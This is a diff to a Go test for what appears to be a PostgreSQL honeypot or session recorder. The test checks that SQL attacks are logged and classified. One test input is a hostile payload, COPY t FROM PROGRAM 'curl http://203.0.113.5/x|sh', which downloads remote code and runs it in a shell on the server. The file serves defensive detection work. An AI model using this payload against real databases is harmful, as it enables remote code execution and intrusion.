@@ -316,12 +316,15 @@ func TestSQLSentAsDriversDoIsRecorded(t *testing.T) {
 	if got := run("select version()"); !strings.HasPrefix(got, "12TDCZ ") || !strings.Contains(got, "PostgreSQL") {
 		t.Fatalf("version by a prepared statement: %q", got)
 	}
-	if got := run("COPY t FROM PROGRAM 'curl http://203.0.113.5/x|sh'"); !strings.HasPrefix(got, "12nCZ") {
+	if got := run("COPY t FROM PROGRAM 'curl http://203.0.113.5/x|sh'"); got != "12EZ " {
+		t.Fatalf("a table there is none of: %q", got)
+	}
+	if got := run("CREATE TABLE t (line text)"); !strings.HasPrefix(got, "12nCZ") {
 		t.Fatalf("a statement without rows: %q", got)
 	}
 	c.Write(pgMessage('X', nil))
 	s := settled(t, rec)[0].Detail.Session
-	if len(s.Commands) != 2 || s.Exploit != "postgres-command-exec" || !slices.Equal(s.URLs, []string{"http://203.0.113.5/x"}) {
+	if len(s.Commands) != 3 || s.Exploit != "postgres-command-exec" || !slices.Equal(s.URLs, []string{"http://203.0.113.5/x"}) {
 		t.Fatalf("%+v", s)
 	}
 
